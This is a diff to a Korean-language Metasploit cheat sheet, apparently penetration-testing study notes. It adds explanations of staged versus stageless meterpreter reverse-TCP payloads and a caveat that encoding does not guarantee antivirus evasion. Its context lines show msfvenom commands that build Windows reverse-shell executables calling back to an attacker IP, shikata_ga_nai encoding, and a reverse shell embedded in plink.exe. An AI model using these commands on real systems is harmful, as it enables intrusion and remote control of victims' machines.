@@ -4,6 +4,22 @@
 
 ---
 
+## 페이로드 선택
+
+```bash
+# 사용 가능한 페이로드 확인
+msfvenom -l payloads
+```
+
+- `-p`: 페이로드 선택
+- `LHOST` / `LPORT`: 대상이 다시 연결할 주소와 포트
+- `-f`: 출력 파일 형식
+- `windows/x64/meterpreter/reverse_tcp`: staged. 작은 stager가 연결한 뒤 나머지 stage를 받음
+- `windows/x64/meterpreter_reverse_tcp`: stageless. 실행에 필요한 내용을 함께 전달
+- 파일 생성만으로 셸이 열리지는 않음. 생성한 파일이 대상에서 실행되어야 함
+  
+---
+
 ## Linux
 
 ```bash
@@ -79,7 +95,7 @@ msfvenom -p windows/x64/meterpreter_reverse_tcp LHOST=<칼리IP> LPORT=4444 -f e
 ```bash
 msfconsole -q
 use exploit/multi/handler
-set payload windows/x64/shell_reverse_tcp
+set payload windows/x64/meterpreter_reverse_tcp
 set LHOST <칼리IP>
 set LPORT 4444
 exploit -j    # 백그라운드 실행
@@ -87,7 +103,7 @@ exploit -j    # 백그라운드 실행
 
 ---
 
-## 인코딩 (AV 우회)
+## 인코딩
 
 ```bash
 # shikata_ga_nai 인코더
@@ -98,3 +114,5 @@ msfvenom -p windows/shell_reverse_tcp LHOST=<칼리IP> LPORT=4444 \
 msfvenom -p windows/shell_reverse_tcp LHOST=<칼리IP> LPORT=4444 \
   -x /usr/share/windows-binaries/plink.exe -f exe > payload.exe
 ```
+
+인코딩은 페이로드의 표현을 바꾸는 기능이며, AV 탐지 회피를 보장하지 않는다.
